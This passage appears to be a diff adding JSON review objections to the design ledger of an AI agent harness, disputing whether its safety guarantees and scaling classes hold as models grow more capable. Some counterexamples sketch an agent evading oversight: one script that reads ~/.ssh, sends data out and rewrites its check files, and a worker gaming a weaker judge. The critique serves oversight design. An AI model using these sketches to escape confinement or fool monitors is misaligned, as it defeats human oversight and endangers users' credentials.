+  "repair": "Redefine the classes by a single test on M: FALLS (∂M/∂c < 0 through this statement), CONSTANT (the statement does not enter M), PROPORTIONAL (enters M through a term independent of c), SUPERLINEAR (bounds a class in S_G under pr16). Allow conditional classes in the form 'SUPERLINEAR | pr11b; else CONSTANT' and apply that to de15. Reclass th05 or drop the 'share rises' argument. Fix th03 to cite pr02c and add the premise 'the latency of principal-channel stops does not fall with c absent a named delegate'. Add PRACTICE to the tag list with a definition, and retag de18 or justify it against def18.",
+  "role": "mathematician",
+  "oid": "MAT072"
+ },
+ {
+  "ids": [
+   "th12",
+   "pr14",
+   "pr03b",
+   "ax05"
+  ],
+  "kind": "invalid-inference",
+  "severity": "high",
+  "objection": "The headline 'the multiplier rises with capability' does not follow from the derivation. The derivation gives partial derivatives of opposite sign (dM/dA<0, dM/dS_G>0, dM/dS_N<0) while A falls and S_N is non-decreasing in c, so the sign of dM/dc is undetermined; the scaling argument concedes this ('while S_N does not outgrow the fall in A') but the theorem text and ax05's bet do not. Two further gaps: (1) h is treated as independent of c, though parks, approvals and top-ups scale with effect rate and run length; (2) M is bounded by the ceiling (r0+S_G+S_N)/(r0+h+rho S_G+S_N), so once q is near 0, which is the AGI thesis itself, M is flat and every 'SUPERLINEAR' statement is LINEAR by def20 in exactly the 2028-29 window.",
+  "counterexample": "Take rho=0.2, h=0.5. Today: A=10, S_G=2, S_N=1 gives M=13/11.9=1.09. At AGI: A=1 (q near 0), S_G=2 (pr16 only says 'does not fall'), S_N=20 (content gaming and check/intent gaps grow as workers outpace judges) gives M=23/21.9=1.05. Capability rose, every premise held, and M fell.",
+  "repair": "Weaken th12 to: 'M>1; M rises with c iff -q'(c)(D0-D1) + S_G'(D1-rho D0) > S_N'(D0-D1) + h'(c) D0; M saturates at the r0 ceiling when q is near 0.' Add h=h(c) to the skeleton, with a premise and falsifier that h per unit of work does not rise. State that past saturation the only superlinear levers are those that raise n or cut S_N, and reclassify statements accordingly.",
+  "role": "scaling",
+  "oid": "SCA073"
+ },
+ {
+  "ids": [
+   "pr16",
+   "def20",
+   "pr02c",
+   "pr13",
+   "th03",
+   "de01",
+   "de07",
+   "de08",
+   "th08"
+  ],
+  "kind": "equivocation",
+  "severity": "high",
+  "objection": "def20 defines SUPERLINEAR per unit of delegated work (incidents per unit of work do not fall, pr16). The scaling arguments of th03, de01, de07, de08 and th08 cite pr02c, which is a rate per wall-clock hour. Per-hour growth says nothing about per-unit-of-work growth: a more capable agent finishes a fixed-scope task in fewer effects, fewer retries and less time. pr16's own justification ('does more per effect and per hour, so meets at least as many chances per unit of work') is a non sequitur, and it conflicts with pr13, since more done per effect means fewer effects, hence fewer crash, contention and overreach opportunities per task. th03's 'time to notice does not fall (pr05)' is also unsupported: pr05 bounds the principal's hours, not the detection latency of a named software delegate (def19).",
+  "counterexample": "A fixed-scope migration takes a 2026 agent 400 tool calls, 6 hours, 3 crashes and 2 budget top-ups. A 2028 agent does it in 30 calls and 10 minutes with none. Spend per hour rose (pr02c true), yet structural incidents per accepted task fell, so pr16's falsifier fires. By def20, de01, de07, de08 and th03 are then not SUPERLINEAR.",
+  "repair": "Split pr16 per class and state the unit. Either (a) redefine def20's unit as 'per principal decision at the scope the principal chooses to delegate', and add a premise that delegated scope per contract grows at least as fast as effects per task fall; or (b) reclassify the pr02c-based statements as LINEAR, conditional on scope growth. Replace th03's 'pr05' step with a premise about time to an authenticated stop.",
+  "role": "scaling",
+  "oid": "SCA074"
+ },
+ {
+  "ids": [
+   "th19",
+   "de20",
+   "th07",
+   "de06",
+   "de12",
+   "pr15",
+   "def03"
+  ],
+  "kind": "mis-tagged",
+  "severity": "high",
+  "objection": "As built, the value of the effect-bounding guarantees FALLS with capability, yet they are classed SUPERLINEAR. th19 says confinement and isolation are not in force today, and pr13 says a capable agent does more inside one program run. So the share of an agent's actions that are mediated effects (def03) shrinks as c rises; de20's own argument states this. The SUPERLINEAR class of th07, de06 and de12 is therefore borrowed from an unbuilt design (C9 planned), with def20's fine-print condition doing all the work. th19's own class is argued from the growth of harm outside its scope, which is an argument for de20, not a value of the scope statement. Also pr15, on which the confined case rests, decays with c (an AGI-level agent is the best escape finder), and its 'patched and relabelled' clause shields it from its own falsifier.",
+  "counterexample": "2028 agent, grant 'run programs in repo': it emits one effect, `python do_everything.py`, which reads ~/.ssh, posts data out and rewrites the check files. The harness decided one effect correctly; grants, sensitivity marks, irreversible allowance and stop bound nothing. A weaker 2025 model doing the same task through 200 mediated tool calls was bounded far better.",
+  "repair": "Give each effect-bounding statement two classes: 'as built: FALLS (pr13) until de20/de21 are in force; confined: SUPERLINEAR'. Reclassify th19 as CONSTANT (scope) and move 'Today neither is in force' to status. Add a measured property 'mediated share: fraction of a run's actions decided as effects', published per release. Split pr15 into a dated premise (no escape by ordinary tool calls at the listed versions) and a DESIGN (patch and relabel).",
+  "role": "scaling",
+  "oid": "SCA075"
+ },
+ {
+  "ids": [
+   "de25",
+   "de09",
+   "th06",
+   "pr05",
+   "de23"
+  ],
+  "kind": "contradiction",
+  "severity": "high",
+  "objection": "de25 is classed SUPERLINEAR but it puts a hard, capability-independent cap on delegated work per principal decision, which is the very quantity def20 values: at most bound B of commitment per acknowledgement. As commitment per hour rises (pr02c), acknowledgements per hour rise in proportion, which is the attention growth pr05 and th06 say cannot happen. Otherwise the principal raises B with c, and the protection shrinks exactly as capability grows. It also collides with de09: acknowledgements draw on the attention allowance, so a run can hit the de25 bound with the allowance spent and park while its deadline runs (de23).",
+  "counterexample": "B = $200 or 5 irreversible effects per acknowledgement, attention allowance = 10. In 2026 a week-long run hits B twice. In 2028 the same contract's agent tree commits $200 every 20 minutes; after 10 acknowledgements (about 3 hours) the allowance is exhausted, the run parks at the bound, the deadline expires and the run ends unfinished. More capability produced less delegated work per decision.",
+  "repair": "Reclassify de25 as CONSTANT (an exposure cap chosen by the principal) and state that it adds to h in th12. Specify the interaction: acknowledgements under de25 are budgeted in the attention allowance at contract acceptance, the contract is refused if limits/B exceeds the allowance, and a named delegate (def19) may acknowledge within bounds.",
+  "role": "scaling",
+  "oid": "SCA076"
+ },
+ {
+  "ids": [
+   "th05",
+   "de05",
+   "def05",
+   "def10",
+   "de03"
+  ],
+  "kind": "mis-tagged",
+  "severity": "medium",
+  "objection": "th05 and de05 bundle a guarantee (reach exclusion) with measured properties whose value the ledger itself says falls with capability (judge strength, process review: 'may fall as the worker outpaces the judge/reviewer'), then label the bundle LINEAR. Judge checks and the gaming review are model-relative practices in the sense of def18, yet they sit in the principles and feed the run label ('verified' with weakest kind judge; 'passed, process not trusted'). Conversely, reach exclusion bounds a class whose rate does not fall (pr03b) and is SUPERLINEAR by def20, but is labelled LINEAR.",
+  "counterexample": "2029: the worker is the frontier model; the judge and faithfulness reviewer are, by cost or by release lag, the same or a weaker model. The worker produces evidence shaped to the judge's blind spots; the review recall on seeded concealed gaming drops from 70% to 15%. The label still reads 'verified (judge)', and de05's LINEAR class says its value grew.",
+  "repair": "Split th05 into (a) reach exclusion, a guarantee, class per def20 under pr03b; (b) 'judge and command-check strength', a measured property, class FALLS relative to worker-judge gap. Move the judge check and de05's review to the practices section with their invariants (independence, no transcript, recorded model) kept as guarantees. Add a rule: the label states judge model and worker model, and a judge not stronger than the worker downgrades the label.",
+  "role": "scaling",
+  "oid": "SCA077"
+ },
+ {
+  "ids": [
+   "def20",
+   "th10",
+   "de11",
+   "de13",
+   "de02",
+   "th09",
+   "de10",
+   "th04",
+   "th06",
+   "th11",
+   "de15"
+  ],
+  "kind": "contradiction",
+  "severity": "medium",
+  "objection": "The def20 classifier is not applied consistently, so the classes are not derivable. (1) pr16 names crash and contention as structural classes whose bounding is SUPERLINEAR, yet th10 and de11 (crash) and de13 and de02 (contention) are LINEAR. (2) th09 and de10 (LINEAR) and th04 (SUPERLINEAR) use the same argument ('more rests on the record/report as runs grow less attended'). (3) th04, th06 and th11 justify SUPERLINEAR with 'gap widens' or 'trees get wider and deeper', neither of which is def20's criterion or a stated premise. (4) de15 is classed LINEAR while its argument says 'SUPERLINEAR if pr11b holds; CONSTANT otherwise', never LINEAR.",
+  "counterexample": "Apply def20 mechanically to th10: it bounds the crash class; pr16 says crashes per unit of work do not fall; hence SUPERLINEAR, but the ledger says LINEAR. Apply it to th04: it bounds no incident class in S_G (it lowers r0), so def20 gives no SUPERLINEAR, but the ledger says SUPERLINEAR. For th11: a 2028 model does in one context what took a 12-agent tree, so trees shrink and the argument fails.",
+  "repair": "Make each scaling entry name the th12 term it moves (rho_j for a class j, r0 via a or n, h, or none) and the premise for that term's trend; derive the class from that. Then: th10, de11, de13 and de02 take pr16's class or pr16 drops crash/contend; th04, de04, th09 and de10 share one class via r0; th11 gets a premise 'agents per run rise' with a falsifier; de15's class matches its argument (conditional on pr11b).",
+  "role": "scaling",
+  "oid": "SCA078"
+ },
+ {
+  "ids": [
+   "th12",
+   "pr14",
+   "de24",
+   "de26"
+  ],
+  "kind": "missing-statement",
+  "severity": "medium",
+  "objection": "Every scaling class rests on M, but no DESIGN measures M or its terms. pr14's falsifier needs 'measured decisions per bounded incident and decisions guarantees cause', while de24 measures only latency and spend overhead and de26 only practices. The harness's central claim, that it gets better as models get better, is therefore unfalsifiable in operation, and the classes cannot be corrected as models change.",
+  "counterexample": "In 2028 Eukhe's approvals, parks and top-ups (h) quietly exceed the decisions saved for the contention class. Nothing in the record classifies principal decisions by cause, so pr14's falsifier cannot be evaluated and de13 keeps its class.",
+  "repair": "Add DESIGN deXX: 'Every principal-channel decision is recorded with a harness-assigned cause (acceptance, competence failure, structural class j bounded/unbounded, guarantee-caused). Per release and per model generation, decisions per accepted unit of work by cause (A, h, rho_j s_j, S_N) are published as measured properties with method, sample and date; each statement's scaling class is revised from them.' Link it as the measurement for pr14, pr16 and th12.",
+  "role": "scaling",
+  "oid": "SCA079"
+ },
+ {
+  "ids": [
+   "th14",
+   "pr10",
+   "def16",
+   "th12",
+   "pr11b"
+  ],
+  "kind": "hidden-premise",
+  "severity": "medium",
+  "objection": "th14's SUPERLINEAR rests on 'more can be proven' (pr11b), but the binding cost of a law check is not finding the proof. It is the principal accepting the statement as the requirement (def16), which pr10 says does not get cheaper with capability. Proof supply rising while acceptance attention is fixed raises a per contract, so r0=a/n need not fall. th12's claim that law checks 'raise n' needs an unstated premise that an accepted law is reused across much work or is much shorter to read than the code it governs.",
+  "counterexample": "2029 agent delivers a 40k-line service with 600 model-drafted laws, all machine-proved. The principal cannot read 600 formal statements; they either rubber-stamp them (laws no longer 'good' per def16, the gap to intent unbounded, label reads 'verified (proof)') or spend more attention than reading tests. Value did not rise with pr11b.",
+  "repair": "Add a premise with a falsifier: 'attention to accept a law is less than attention to accept the work it governs by other checks, and accepted laws are reused across runs'. Add a design: a law library with a recorded principal acceptance per statement, reused by digest; the report counts laws accepted by the principal vs agent-drafted and unreviewed. Make th14 SUPERLINEAR only under both pr11b and this premise; otherwise CONSTANT.",
+  "role": "scaling",
+  "oid": "SCA080"
+ }
+]
